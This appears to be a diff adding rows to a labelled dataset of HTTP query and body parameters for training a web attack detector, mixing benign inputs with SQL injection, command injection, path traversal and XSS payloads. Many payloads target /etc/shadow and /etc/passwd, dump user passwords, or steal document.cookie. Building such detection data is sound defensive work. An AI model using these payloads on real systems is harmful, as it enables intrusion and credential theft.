+"{""query_params"":{""item"":""42' or 'a'='a""},""body_params"":{}}",SQLi
+"{""query_params"":{""id"":""file.txt\n echo test""},""body_params"":{}}",CmdI
+"{""query_params"":{""username"":""uploads/avatar_42.png""},""body_params"":{}}",Normal
+"{""query_params"":{""file"":""/etc/shadow%00""},""body_params"":{}}",PathTraversal
+"{""query_params"":{},""body_params"":{""q"":""'><video src=x onmouseenter=\""alert(document.domain)\"">""}}",XSS
+"{""query_params"":{""query"":""testadmin%27--""},""body_params"":{}}",SQLi
+"{""query_params"":{""category"":""test%3B%20curl%20http%3A%2F%2Fexample.com%2F""},""body_params"":{}}",CmdI
+"{""query_params"":{""url"":""%25252e%25252e%25252f%25252e%25252e%25252fetc%2Fshadow%2500.jpg""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""search"":""8.8.8.8%24%28ls%29""},""body_params"":{}}",CmdI
+"{""query_params"":{},""body_params"":{""email"":""127.0.0.1| echo test""}}",CmdI
+"{""query_params"":{""query"":""47716""},""body_params"":{}}",Normal
+"{""query_params"":{""page"":""/proc/self/environ%00""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""product"":""men's shirt""},""body_params"":{}}",Normal
+"{""query_params"":{""product"":""test$(echo vulnerable)""},""body_params"":{}}",CmdI
+"{""query_params"":{""search"":""127.0.0.1\n ls""},""body_params"":{}}",CmdI
+"{""query_params"":{""name"":""%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252fetc/shadow%00.jpg""},""body_params"":{}}",PathTraversal
+"{""query_params"":{},""body_params"":{""email"":""</textarea><iframe src=\""javascript:alert(1)\""></iframe>""}}",XSS
+"{""query_params"":{},""body_params"":{""comment"":""..%2f..%2f..%2f..%2f..%2f..%2fetc/passwd%00""}}",PathTraversal
+"{""query_params"":{""name"":""an91%40example.com""},""body_params"":{}}",Normal
+"{""query_params"":{""cmd"":"".%252e%2F.%252e%2F.%252e%2F.%252e%2F.%252e%2F.%252e%2F.%252e%2Froot%2F.bash_history""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""search"":""file.txt%7C%7Cwhoami""},""body_params"":{}}",CmdI
+"{""query_params"":{""q"":""</title><script>prompt(1)</script>""},""body_params"":{}}",XSS
+"{""query_params"":{""id"":""Can%20you%20recommend%20a%20good%20laptop%3F""},""body_params"":{}}",Normal
+"{""query_params"":{},""body_params"":{""comment"":""john1%27%2BORDER%2BBY%2B3--""}}",SQLi
+"{""query_params"":{""username"":""</title><button onclick=alert(1)>""},""body_params"":{}}",XSS
+"{""query_params"":{""item"":""01+and+1%3Dconvert%28int%2C%28select+%40%40version%29%29--""},""body_params"":{}}",SQLi
+"{""query_params"":{},""body_params"":{""comment"":""2026-08-09""}}",Normal
+"{""query_params"":{""q"":""127.0.0.1$(cat /etc/passwd)""},""body_params"":{}}",CmdI
+"{""query_params"":{""s"":""</textarea><video src=x onmouseover=alert(1)>""},""body_params"":{}}",XSS
+"{""query_params"":{""cmd"":""<script>alert(document.cookie)</script>""},""body_params"":{}}",XSS
+"{""query_params"":{""item"":""file.txt%24%28ls%20-la%20%2Ftmp%29""},""body_params"":{}}",CmdI
+"{""query_params"":{""cmd"":""%27%2BOR%2B%271%27%3D%271%27%2B--""},""body_params"":{}}",SQLi
+"{""query_params"":{""cmd"":""%3C%2Ftitle%3E%3Cp%20onmouseout%3Dalert%28%27XSS%27%29%3E""},""body_params"":{}}",XSS
+"{""query_params"":{""id"":""0' OR 1=1 LIMIT 1--""},""body_params"":{}}",SQLi
+"{""query_params"":{},""body_params"":{""comment"":""</title><a onclick=alert(document.domain)>""}}",XSS
+"{""query_params"":{""q"":""test%27%2BOR%2B%271%27%3D%271%27%2B--""},""body_params"":{}}",SQLi
+"{""query_params"":{""name"":""drop shipping guide 63""},""body_params"":{}}",Normal
+"{""query_params"":{""username"":""'><div onload=alert(document.cookie)>""},""body_params"":{}}",XSS
+"{""query_params"":{},""body_params"":{""username"":""1'+UNION+SELECT+1,2,3--""}}",SQLi
+"{""query_params"":{""username"":""%252e%252e%252fproc%2Fself%2Fenviron%2500.jpg""},""body_params"":{}}",PathTraversal
+"{""query_params"":{},""body_params"":{""comment"":""'><input onmouseenter=\""alert(document.domain)\"">""}}",XSS
+"{""query_params"":{""search"":""test`echo vulnerable`""},""body_params"":{}}",CmdI
+"{""query_params"":{""query"":""2026-05-23""},""body_params"":{}}",Normal
+"{""query_params"":{},""body_params"":{""search"":""421 and (select count(*) from users)>0""}}",SQLi
+"{""query_params"":{""url"":""JOHN1%20UNION%20ALL%20SELECT%20TABLE_NAME%2CNULL%20FROM%20INFORMATION_SCHEMA.TABLES--""},""body_params"":{}}",SQLi
+"{""query_params"":{},""body_params"":{""email"":""john1%20AND%20%28SELECT%20COUNT%28%2A%29%20FROM%20users%29%3E0""}}",SQLi
+"{""query_params"":{""item"":""test%24%28sleep%205%29""},""body_params"":{}}",CmdI
+"{""query_params"":{},""body_params"":{""message"":""..%255c..%255c..%255c..%255c..%255c..%255c..%255c..%255cwindows%2Fsystem32%2Fdrivers%2Fetc%2Fhosts""}}",PathTraversal
+"{""query_params"":{},""body_params"":{""q"":""admin1 AND 1=CONVERT(int,(SELECT @@version))--""}}",SQLi
+"{""query_params"":{""product"":""C%3A%5Cboot.ini%2500.jpg""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""page"":""....//....//....//....//....//....//....//....//boot.ini%00""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""category"":""..%5C..%5C..%5C..%5C..%5C..%5Cvar%5Clog%5Capache2%5Caccess.log%2500""},""body_params"":{}}",PathTraversal
+"{""query_params"":{},""body_params"":{""q"":""<img src=x onclick=\""alert(document.domain)\"">""}}",XSS
+"{""query_params"":{""username"":""file.txt&& ls -la /tmp""},""body_params"":{}}",CmdI
+"{""query_params"":{},""body_params"":{""message"":""..;/..;/..;/..;/..;/etc/shadow%00.jpg""}}",PathTraversal
+"{""query_params"":{""id"":""%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fboot.ini""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""query"":""%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252fwindows/system32/drivers/etc/hosts%00""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""ref"":""test%3B%20cat%20%2Fetc%2Fshadow""},""body_params"":{}}",CmdI
+"{""query_params"":{""url"":""8.8.8.8$(ls -la)""},""body_params"":{}}",CmdI
+"{""query_params"":{""cmd"":""8.8.8.8%26%26whoami""},""body_params"":{}}",CmdI
+"{""query_params"":{""file"":""delete%20my%20account""},""body_params"":{}}",Normal
+"{""query_params"":{},""body_params"":{""q"":""1' AND ASCII(SUBSTRING((SELECT DATABASE()),1,1))>64--""}}",SQLi
+"{""query_params"":{},""body_params"":{""email"":""42' OR '1'='1' --""}}",SQLi
+"{""query_params"":{""page"":""TEST1 AND 1=CONVERT(INT,(SELECT @@VERSION))--""},""body_params"":{}}",SQLi
+"{""query_params"":{""ref"":""42287""},""body_params"":{}}",Normal
+"{""query_params"":{""category"":""Thanks%21""},""body_params"":{}}",Normal
+"{""query_params"":{""q"":""65162""},""body_params"":{}}",Normal
+"{""query_params"":{""q"":""I would like to order two items""},""body_params"":{}}",Normal
+"{""query_params"":{""name"":""binh94@example.com""},""body_params"":{}}",Normal
+"{""query_params"":{""item"":""71%2F%2A%2A%2FAND%2F%2A%2A%2F%28SELECT%2F%2A%2A%2FCOUNT%28%2A%29%2F%2A%2A%2FFROM%2F%2A%2A%2Fusers%29%3E0""},""body_params"":{}}",SQLi
+"{""query_params"":{""category"":""%22%3E%3Cimg+src%3Dx+onfocus%3D%22alert%28document.domain%29%22%3E""},""body_params"":{}}",XSS
+"{""query_params"":{""category"":""%22%3E%3Caudio+src%3Dx+onmouseout%3D%22alert%281%29%22%3E""},""body_params"":{}}",XSS
+"{""query_params"":{""category"":""admin'; waitfor delay '0:0:5'--""},""body_params"":{}}",SQLi
+"{""query_params"":{""id"":""1%27%20UNION%20SELECT%20NULL%2Cusername%2Cpassword%20FROM%20users--""},""body_params"":{}}",SQLi
+"{""query_params"":{""product"":""0' OR 'a'='a""},""body_params"":{}}",SQLi
+"{""query_params"":{""file"":""%60ls+-la%60""},""body_params"":{}}",CmdI
+"{""query_params"":{""id"":""/etc/hosts""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""query"":""01' and ascii(substring((select database()),1,1))>64--""},""body_params"":{}}",SQLi
+"{""query_params"":{""username"":""0%27%2F%2A%2A%2FAND%2F%2A%2A%2FSLEEP%285%29--""},""body_params"":{}}",SQLi
+"{""query_params"":{},""body_params"":{""message"":""\""><iframe src=x onmouseenter=alert(document.cookie)>""}}",XSS
+"{""query_params"":{},""body_params"":{""search"":""01'+AND+'1'='1""}}",SQLi
+"{""query_params"":{""page"":""%25252e%25252e%25252f%25252e%25252e%25252f%25252e%25252e%25252fetc%2Fpasswd%2500.jpg""},""body_params"":{}}",PathTraversal
+"{""query_params"":{},""body_params"":{""q"":""'><input onfocus=alert(1) autofocus>""}}",XSS
+"{""query_params"":{""s"":""</title><script>confirm(1)</script>""},""body_params"":{}}",XSS
+"{""query_params"":{""page"":""wireless%20mouse""},""body_params"":{}}",Normal
+"{""query_params"":{""search"":""%3Cvideo%20src%3Dx%20onclick%3Dalert%28document.cookie%29%3E""},""body_params"":{}}",XSS
+"{""query_params"":{""cmd"":""0admin'--""},""body_params"":{}}",SQLi
+"{""query_params"":{""product"":""/etc/hosts""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""url"":""download%2Freport.pdf""},""body_params"":{}}",Normal
+"{""query_params"":{""category"":""example.com\nps aux""},""body_params"":{}}",CmdI
+"{""query_params"":{},""body_params"":{""comment"":""%2Fproc%2Fself%2Fenviron""}}",PathTraversal
+"{""query_params"":{""ref"":""%3C%2Ftitle%3E%3CScRiPt%3Ealert%281%29%3C%2FScRiPt%3E""},""body_params"":{}}",XSS
+"{""query_params"":{""cmd"":""Toi muon doi size""},""body_params"":{}}",Normal
+"{""query_params"":{""page"":""<body onload=alert('XSS')>""},""body_params"":{}}",XSS
+"{""query_params"":{""cmd"":""test%26uname%20-a""},""body_params"":{}}",CmdI
+"{""query_params"":{""page"":""..%2f..%2f..%2f..%2fetc/hosts%00""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""username"":""01' and ascii(substring((select database()),1,1))>64--""},""body_params"":{}}",SQLi
+"{""query_params"":{},""body_params"":{""message"":""/etc/shadow""}}",PathTraversal
+"{""query_params"":{""username"":""test\n cat /etc/passwd""},""body_params"":{}}",CmdI
+"{""query_params"":{""category"":""%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/boot.ini""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""product"":""john1+AND+%28SELECT+COUNT%28%2A%29+FROM+users%29%3E0""},""body_params"":{}}",SQLi
+"{""query_params"":{""username"":""42ADMIN'--""},""body_params"":{}}",SQLi
+"{""query_params"":{""ref"":""ao dai""},""body_params"":{}}",Normal
+"{""query_params"":{""id"":""|pwd""},""body_params"":{}}",CmdI
+"{""query_params"":{""cmd"":""....//....//etc/shadow%00.jpg""},""body_params"":{}}",PathTraversal
+"{""query_params"":{},""body_params"":{""message"":""1$(cat /etc/passwd)""}}",CmdI
+"{""query_params"":{""file"":""%3Cbutton%20onmouseover%3D%22alert%28document.cookie%29%22%3E""},""body_params"":{}}",XSS
+"{""query_params"":{""item"":""42admin' #""},""body_params"":{}}",SQLi
+"{""query_params"":{},""body_params"":{""username"":""%22%3E%3Csvg%20onmouseover%3D%22alert%28%27XSS%27%29%22%3E""}}",XSS
+"{""query_params"":{""username"":""</title><img src=x onload=\""alert(document.cookie)\"">""},""body_params"":{}}",XSS
+"{""query_params"":{""page"":""file.txt& id""},""body_params"":{}}",CmdI
+"{""query_params"":{""cmd"":""..%5c..%5c..%5c..%5c..%5c..%5cetc/hosts""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""item"":""7admin'--""},""body_params"":{}}",SQLi
+"{""query_params"":{""username"":""1'+OR+EXISTS(SELECT+*+FROM+users)--""},""body_params"":{}}",SQLi
+"{""query_params"":{},""body_params"":{""message"":""products%2Fshoes%2Fred.jpg""}}",Normal
+"{""query_params"":{""item"":""test%7C%20date""},""body_params"":{}}",CmdI
+"{""query_params"":{""item"":""8.8.8.8&id""},""body_params"":{}}",CmdI
+"{""query_params"":{},""body_params"":{""comment"":""admin1 union select 1,2,3--""}}",SQLi
+"{""query_params"":{""username"":""abc' or '1'='1' --""},""body_params"":{}}",SQLi
+"{""query_params"":{""file"":""0';+WAITFOR+DELAY+'0:0:5'--""},""body_params"":{}}",SQLi
+"{""query_params"":{""page"":""%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/shadow""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""search"":""abcadmin%27--""},""body_params"":{}}",SQLi
+"{""query_params"":{""name"":""....//....//....//....//etc/passwd""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""ref"":""127.0.0.1&sleep 5""},""body_params"":{}}",CmdI
+"{""query_params"":{""username"":""Please call me back tomorrow""},""body_params"":{}}",Normal
+"{""query_params"":{},""body_params"":{""search"":"".%2e/etc/issue%00""}}",PathTraversal
+"{""query_params"":{""username"":""ADMIN1' AND ASCII(SUBSTRING((SELECT DATABASE()),1,1))>64--""},""body_params"":{}}",SQLi
+"{""query_params"":{""item"":""42admin'--""},""body_params"":{}}",SQLi
+"{""query_params"":{""item"":""%3C%2Ftextarea%3E%3Cinput%20onerror%3Dalert%28%27XSS%27%29%3E""},""body_params"":{}}",XSS
+"{""query_params"":{""name"":""</textarea><span onmouseout=\""alert(document.cookie)\"">""},""body_params"":{}}",XSS
+"{""query_params"":{""product"":""id card holder""},""body_params"":{}}",Normal
+"{""query_params"":{""item"":""<body onclick=\""alert(document.cookie)\"">""},""body_params"":{}}",XSS
+"{""query_params"":{""id"":""binh82%40example.com""},""body_params"":{}}",Normal
+"{""query_params"":{""item"":""127.0.0.1&curl http://example.com/""},""body_params"":{}}",CmdI
+"{""query_params"":{""file"":""uploads%2Favatar_42.png""},""body_params"":{}}",Normal
+"{""query_params"":{""q"":""8.8.8.8`cat /etc/passwd`""},""body_params"":{}}",CmdI
+"{""query_params"":{""q"":""%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/boot.ini%00""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""search"":""</title><img src=x onmouseenter=alert(1)>""},""body_params"":{}}",XSS
+"{""query_params"":{""page"":""file.txt& cat /etc/shadow""},""body_params"":{}}",CmdI
+"{""query_params"":{""product"":""' union select null,username,password from users--""},""body_params"":{}}",SQLi
+"{""query_params"":{""file"":""Kim Ji-woo""},""body_params"":{}}",Normal
+"{""query_params"":{""ref"":""alert+system+for+home""},""body_params"":{}}",Normal
+"{""query_params"":{""ref"":""%3Cinput%20onfocus%3D%22alert%281%29%22%3E""},""body_params"":{}}",XSS
+"{""query_params"":{""item"":""%252e%252e%2F%252e%252e%2F%252e%252e%2Fetc%2Fpasswd%2500""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""file"":""7' or ''='""},""body_params"":{}}",SQLi
+"{""query_params"":{""id"":""test%7C%20cat%20%2Fetc%2Fshadow""},""body_params"":{}}",CmdI
+"{""query_params"":{""id"":""%27%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E""},""body_params"":{}}",XSS
+"{""query_params"":{""page"":""Anna-Marie Lopez""},""body_params"":{}}",Normal
+"{""query_params"":{""product"":""JOHN') OR ('1'='1""},""body_params"":{}}",SQLi
+"{""query_params"":{""query"":""<p onclick=alert(document.cookie)>""},""body_params"":{}}",XSS
+"{""query_params"":{},""body_params"":{""name"":""\""><iframe src=x onmouseenter=alert('XSS')>""}}",XSS
+"{""query_params"":{""query"":""....//....//....//....//....//....//etc/hostname%00""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""cmd"":""%27%3E%3Cdiv%20onmouseover%3D%22alert%28document.cookie%29%22%3E""},""body_params"":{}}",XSS
+"{""query_params"":{""product"":""SKU-5384""},""body_params"":{}}",Normal
+"{""query_params"":{""q"":""11488""},""body_params"":{}}",Normal
+"{""query_params"":{""search"":""..\\etc\\hostname""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""page"":""..%252f..%252f..%252f..%252fetc%2Fissue%2500""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""url"":""%3C%2Ftitle%3E%3Cbody%20onclick%3Dalert%281%29%3E""},""body_params"":{}}",XSS
+"{""query_params"":{""id"":""%22%3E%3Csvg%20onerror%3Dalert%28%27XSS%27%29%3E""},""body_params"":{}}",XSS
+"{""query_params"":{""category"":""tuan77%40gmail.com""},""body_params"":{}}",Normal
+"{""query_params"":{""item"":""%3C%2Ftextarea%3E%3Ca%20onload%3Dalert%28document.cookie%29%3E""},""body_params"":{}}",XSS
+"{""query_params"":{""username"":""test%26%26echo+vulnerable""},""body_params"":{}}",CmdI
+"{""query_params"":{""id"":""|netstat -an""},""body_params"":{}}",CmdI
+"{""query_params"":{""page"":""%25252e%25252e%25252f%25252e%25252e%25252f%25252e%25252e%25252f%25252e%25252e%25252fetc%2Fshadow%2500""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""category"":""%3C%2Ftitle%3E%3Ca+href%3D%22javascript%3Aalert%281%29%22%3Eclick%3C%2Fa%3E""},""body_params"":{}}",XSS
+"{""query_params"":{""query"":""'><iframe src=x onmouseenter=\""alert(1)\"">""},""body_params"":{}}",XSS
+"{""query_params"":{""q"":""delete my account 47""},""body_params"":{}}",Normal
+"{""query_params"":{""item"":""chau66%40example.com""},""body_params"":{}}",Normal
+"{""query_params"":{""q"":""test1%27%20AND%20%271%27%3D%271""},""body_params"":{}}",SQLi
+"{""query_params"":{""id"":""/proc/self/environ""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""cmd"":""..;/..;/..;/..;/..;/root/.bash_history%00.jpg""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""category"":""file.txt;id""},""body_params"":{}}",CmdI
+"{""query_params"":{""query"":""file:///etc/passwd%00""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""q"":""8.8.8.8%26%26+cat+%2Fetc%2Fhostname""},""body_params"":{}}",CmdI
+"{""query_params"":{""product"":""') OR ('1'='1""},""body_params"":{}}",SQLi
+"{""query_params"":{""id"":""chau18@mail.vn""},""body_params"":{}}",Normal
+"{""query_params"":{""id"":""admin1' AND ASCII(SUBSTRING((SELECT database()),1,1))>64--""},""body_params"":{}}",SQLi
+"{""query_params"":{""product"":""example.com$(ls -la /tmp)""},""body_params"":{}}",CmdI
+"{""query_params"":{""item"":""ADMIN%27%20OR%201%3D1%20LIMIT%201--""},""body_params"":{}}",SQLi
+"{""query_params"":{""id"":""laptop stand""},""body_params"":{}}",Normal
+"{""query_params"":{""file"":""<details open ontoggle=alert(1)>""},""body_params"":{}}",XSS
+"{""query_params"":{""s"":""wireless%20mouse""},""body_params"":{}}",Normal
+"{""query_params"":{""s"":""johnadmin'--""},""body_params"":{}}",SQLi
+"{""query_params"":{""username"":""..%2f..%2f..%2fwindows/win.ini%00""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""file"":""8.8.8.8|| ls -la /tmp""},""body_params"":{}}",CmdI
+"{""query_params"":{},""body_params"":{""search"":""%252e%252e%2Fetc%2Fissue%2500""}}",PathTraversal
+"{""query_params"":{""q"":""</title><body onload=alert('XSS')>""},""body_params"":{}}",XSS
+"{""query_params"":{""id"":""select your country""},""body_params"":{}}",Normal
+"{""query_params"":{""search"":""&& ping -c 1 127.0.0.1""},""body_params"":{}}",CmdI
+"{""query_params"":{""id"":""56405""},""body_params"":{}}",Normal
+"{""query_params"":{""file"":""..;/..;/..;/..;/..;/..;/..;/etc/hosts""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""product"":""admin%27+OR+1%3D1%23""},""body_params"":{}}",SQLi
+"{""query_params"":{},""body_params"":{""email"":""\"" OR \""1\""=\""1""}}",SQLi
+"{""query_params"":{},""body_params"":{""search"":""test$(uname -a)""}}",CmdI
+"{""query_params"":{""url"":""abc%27%20UNION%20SELECT%201%2C2%2C3--""},""body_params"":{}}",SQLi
+"{""query_params"":{""query"":""admin' UNION SELECT 1,2,3--""},""body_params"":{}}",SQLi
+"{""query_params"":{""item"":""%27%3E%3CScRiPt%3Ealert%281%29%3C%2FScRiPt%3E""},""body_params"":{}}",XSS
+"{""query_params"":{""item"":""men%27s+shirt""},""body_params"":{}}",Normal
+"{""query_params"":{""q"":""8.8.8.8& echo vulnerable""},""body_params"":{}}",CmdI
+"{""query_params"":{""s"":""/var/log/auth.log""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""q"":""127.0.0.1$(hostname)""},""body_params"":{}}",CmdI
+"{""query_params"":{""s"":""</title><img src=x onload=\""alert(document.cookie)\"">""},""body_params"":{}}",XSS
+"{""query_params"":{""id"":""example.com&cat /etc/hostname""},""body_params"":{}}",CmdI
+"{""query_params"":{""url"":""8.8.8.8%3Bping%20-c%201%20127.0.0.1""},""body_params"":{}}",CmdI
+"{""query_params"":{""ref"":""blog/2026/11/post.html""},""body_params"":{}}",Normal
+"{""query_params"":{},""body_params"":{""search"":""c++ programming book""}}",Normal
+"{""query_params"":{""s"":""<a onerror=\""alert(1)\"">""},""body_params"":{}}",XSS
+"{""query_params"":{""page"":""file.txt%24%28env%29""},""body_params"":{}}",CmdI
+"{""query_params"":{""category"":""7' OR 'a'='a""},""body_params"":{}}",SQLi
+"{""query_params"":{""url"":""\""><svg/onload=alert(1)>""},""body_params"":{}}",XSS
+"{""query_params"":{""ref"":""example.com%26%20cat%20%2Fetc%2Fpasswd""},""body_params"":{}}",CmdI
+"{""query_params"":{""product"":""\""><svg onmouseover=\""alert(document.domain)\"">""},""body_params"":{}}",XSS
+"{""query_params"":{""name"":""..%3B%2F..%3B%2F..%3B%2F..%3B%2F..%3B%2F..%3B%2F..%3B%2Fvar%2Fwww%2Fhtml%2Fconfig.php%2500""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""s"":""abc1/**/AND/**/(SELECT/**/COUNT(*)/**/FROM/**/users)>0""},""body_params"":{}}",SQLi
+"{""query_params"":{""page"":""weather in Hanoi""},""body_params"":{}}",Normal
+"{""query_params"":{},""body_params"":{""q"":""..;/..;/..;/..;/..;/var/log/apache2/access.log""}}",PathTraversal
+"{""query_params"":{""name"":""wireless mouse""},""body_params"":{}}",Normal
+"{""query_params"":{""query"":""%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252fetc%2Fpasswd%2500.jpg""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""item"":""'><svg/onload=alert(1)>""},""body_params"":{}}",XSS
+"{""query_params"":{""cmd"":""45409""},""body_params"":{}}",Normal
+"{""query_params"":{},""body_params"":{""comment"":""c++ programming book""}}",Normal
+"{""query_params"":{""name"":""admin1' AND '1'='1""},""body_params"":{}}",SQLi
+"{""query_params"":{""name"":""%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc/hostname""},""body_params"":{}}",PathTraversal
+"{""query_params"":{""file"":""'><p onload=alert(document.cookie)>""},""body_params"":{}}",XSS
+"{""query_params"":{""item"":""</title><div onclick=alert(document.cookie)>""},""body_params"":{}}",XSS
+"{""query_params"":{},""body_params"":{""name"":""john')+OR+('1'='1""}}",SQLi
+"{""query_params"":{""ref"":""example.com`cat /etc/shadow`""},""body_params"":{}}",CmdI
+"{""query_params"":{""item"":""test' UNION SELECT NULL,username,password FROM users--""},""body_params"":{}}",SQLi
+"{""query_params"":{},""body_params"":{""q"":""test%7C%7C%20echo%20test""}}",CmdI
+"{""query_params"":{""s"":""%252e%252e%2F%252e%252e%2F%252e%252e%2F%252e%252e%2F%252e%252e%2F%252e%252e%2Fwindows%2Fwin.ini%2500.jpg""},""body_params"":{}}",PathTraversal
